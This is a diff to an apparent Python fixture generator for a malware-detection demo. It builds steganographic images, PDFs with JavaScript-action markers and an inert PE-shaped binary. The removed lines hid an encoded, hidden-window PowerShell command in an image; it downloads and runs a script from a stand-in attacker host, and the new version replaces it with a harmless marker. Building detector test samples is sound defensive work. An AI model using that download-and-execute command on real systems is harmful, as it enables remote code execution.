@@ -1,69 +1,96 @@
-import os
+import struct
+from pathlib import Path
+
 import numpy as np
 from PIL import Image
 
-print("[*] Generating controlled test artifacts for panel defense...\n")
-
-# =====================================================================
-# VECTOR B: Media Forensics (Clean vs. Malicious Stego)
-# =====================================================================
-
-# 1. Clean Reference Image
-# Uniform color field with minimal noise -> Low Shannon entropy (< 4.0)
-clean_data = np.zeros((300, 300, 3), dtype=np.uint8)
-clean_data[:, :] = [45, 85, 125]  # Slate blue tint
-clean_img = Image.fromarray(clean_data)
-clean_img.save("clean_reference.png")
-print("[+] Created: clean_reference.png")
-print("    Expected Verdict: BENIGN MEDIA | Low Entropy (~1.0 - 3.5)\n")
-
-# 2. Malicious Steganography Image
-# High-entropy carrier + injected C2 reverse shell script in Red LSB
-width, height = 300, 300
-noise = np.random.randint(0, 256, (height, width, 3), dtype=np.uint8)
-
-c2_payload = (
-    "MALICIOUS_STAGE_1::cmd.exe /c powershell -nop -w hidden "
-    "-enc aWV4IChOZXctT2JqZWN0IE5ldC5XZWJDbGllbnQpLkRvd25sb2FkU3RyaW5nKCdodHRwOi8vYXR0YWNrZXIuY29tL3NoZWxsLnBzMScp"
-)
-payload_bytes = c2_payload.encode('utf-8')
-
-# Flatten Red channel and manipulate as standard Python integers to avoid uint8 overflow
-flat_red = noise[:, :, 0].flatten().astype(np.int32)
-for byte_idx, byte_val in enumerate(payload_bytes):
-    for bit_idx in range(8):
-        bit = (byte_val >> (7 - bit_idx)) & 1
-        pos = byte_idx * 8 + bit_idx
-        if pos < len(flat_red):
-            flat_red[pos] = (flat_red[pos] & 0xFE) | bit  # 0xFE (254) clears the LSB safely
-
-noise[:, :, 0] = flat_red.astype(np.uint8).reshape((height, width))
-stego_img = Image.fromarray(noise)
-stego_img.save("malicious_stego.png")
-print("[+] Created: malicious_stego.png")
-print("    Expected Verdict: MALICIOUS / STEGO EMBEDDED | Entropy > 7.5 | LSB text visible\n")
+DEFAULT_OUTPUT_DIR = Path(__file__).resolve().parent / "samples" / "generated"
 
 
-# =====================================================================
-# VECTOR A: Executable Triage (Synthetic Packed Binary)
-# =====================================================================
+def generate_test_samples(output_dir: Path | str = DEFAULT_OUTPUT_DIR) -> dict[str, Path]:
+    """Generate deterministic, harmless fixtures for the Threat Lens demo."""
+    output_dir = Path(output_dir)
+    output_dir.mkdir(parents=True, exist_ok=True)
 
-# Generates an unexecutable binary skeleton with valid PE headers,
-# dense opcode sections, and UPX packer tags to test CNN activations.
-pe_stream = bytearray(b"MZ\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xff\xff\x00\x00")
-pe_stream.extend(b"\x00" * (0x3C - len(pe_stream)))
-pe_stream.extend((0x80).to_bytes(4, 'little'))  # Offset to PE Header
-pe_stream.extend(b"\x00" * (0x80 - len(pe_stream)))
-pe_stream.extend(b"PE\x00\x00\x4c\x01\x03\x00")  # 32-bit PE marker
-pe_stream.extend(b"\x00" * 32)
-pe_stream.extend(b"UPX0\x00\x00\x00\x00")         # Section header signature
-pe_stream.extend(os.urandom(12000))               # Simulated packed shellcode payload
-pe_stream.extend(b"UPX1\x00\x00\x00\x00")
-pe_stream.extend(os.urandom(28000))
+    print("[*] Generating controlled Threat Lens test artifacts...\n")
 
-with open("malicious_simulated.exe", "wb") as f:
-    f.write(pe_stream)
+    clean_data = np.zeros((300, 300, 3), dtype=np.uint8)
+    clean_data[:, :] = [45, 85, 125]
+    clean_image = output_dir / "clean_reference.png"
+    Image.fromarray(clean_data).save(clean_image)
+    print(f"[+] {clean_image.name} — expected low entropy")
 
-print("[+] Created: malicious_simulated.exe")
-print("    Expected Verdict: Vector A Execution | Hotspot Activation on Payload Blocks\n")
-print("[✓] All sample artifacts generated successfully.")
+    rng = np.random.default_rng(20261212)
+    noise = rng.integers(0, 256, (300, 300, 3), dtype=np.uint8)
+    payload = b"THREATLENS_DEMO_LSB_PAYLOAD::STATIC_TEST_ONLY"
+    red = noise[:, :, 0].reshape(-1).astype(np.uint8)
+    for bit_index in range(len(payload) * 8):
+        byte_value = payload[bit_index // 8]
+        bit_value = (byte_value >> (7 - (bit_index % 8))) & 1
+        red[bit_index] = (red[bit_index] & 0xFE) | bit_value
+    noise[:, :, 0] = red.reshape((300, 300))
+    stego_image = output_dir / "malicious_stego.png"
+    Image.fromarray(noise).save(stego_image)
+    print(f"[+] {stego_image.name} — high-entropy carrier with a known demo marker")
+
+    # Synthetic PDF text fixtures with real newline bytes, not exploit payloads.
+    clean_pdf = (
+        b"%PDF-1.4\n"
+        b"1 0 obj << /Type /Catalog /Pages 2 0 R >> endobj\n"
+        b"2 0 obj << /Type /Pages /Kids [3 0 R] /Count 1 >> endobj\n"
+        b"3 0 obj << /Type /Page /Parent 2 0 R >> endobj\n"
+        b"%%EOF\n"
+    )
+    clean_pdf_path = output_dir / "clean_reference.pdf"
+    clean_pdf_path.write_bytes(clean_pdf)
+    print(f"[+] {clean_pdf_path.name} — no selected active-content tokens")
+
+    suspicious_pdf = (
+        b"%PDF-1.4\n"
+        b"1 0 obj << /Type /Catalog /Pages 2 0 R /OpenAction << /S /JavaScript /JS (THREATLENS_DEMO_MARKER) >> >> endobj\n"
+        b"2 0 obj << /Type /Pages /Kids [3 0 R] /Count 1 >> endobj\n"
+        b"3 0 obj << /Type /Page /Parent 2 0 R >> endobj\n"
+        b"%%EOF\n"
+    )
+    suspicious_pdf_path = output_dir / "suspicious_pdf_demo.pdf"
+    suspicious_pdf_path.write_bytes(suspicious_pdf)
+    print(f"[+] {suspicious_pdf_path.name} — synthetic /OpenAction + /JavaScript markers")
+
+    # Inert PE-shaped bytes. The .bin extension discourages accidental execution.
+    pe = bytearray(0x80)
+    pe[:16] = b"MZ\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xff\xff\x00\x00"
+    pe[0x3C:0x40] = struct.pack("<I", 0x80)
+    pe.extend(b"PE\x00\x00")
+    pe.extend(struct.pack("<HHIIIHH", 0x014C, 3, 0, 0, 0, 0x00E0, 0x010F))
+
+    optional_header = bytearray(0xE0)
+    optional_header[0:2] = struct.pack("<H", 0x010B)
+    optional_header[2] = 14
+    optional_header[16:20] = struct.pack("<I", 0x1000)
+    optional_header[20:24] = struct.pack("<I", 0x1000)
+    optional_header[24:28] = struct.pack("<I", 0x2000)
+    optional_header[28:32] = struct.pack("<I", 0x00400000)
+    optional_header[32:36] = struct.pack("<I", 0x1000)
+    optional_header[36:40] = struct.pack("<I", 0x0200)
+    pe.extend(optional_header)
+    pe.extend(b"UPX0\x00\x00\x00\x00")
+    pe.extend(rng.bytes(12_000))
+    pe.extend(b"UPX1\x00\x00\x00\x00")
+    pe.extend(rng.bytes(28_000))
+
+    pe_path = output_dir / "synthetic_pe_fixture.bin"
+    pe_path.write_bytes(pe)
+    print(f"[+] {pe_path.name} — inert PE-shaped fixture (not malware)")
+
+    print("\n[✓] Demo test artifacts generated.")
+    return {
+        "clean_image": clean_image,
+        "stego_image": stego_image,
+        "clean_pdf": clean_pdf_path,
+        "suspicious_pdf": suspicious_pdf_path,
+        "pe_fixture": pe_path,
+    }
+
+
+if __name__ == "__main__":
+    generate_test_samples()
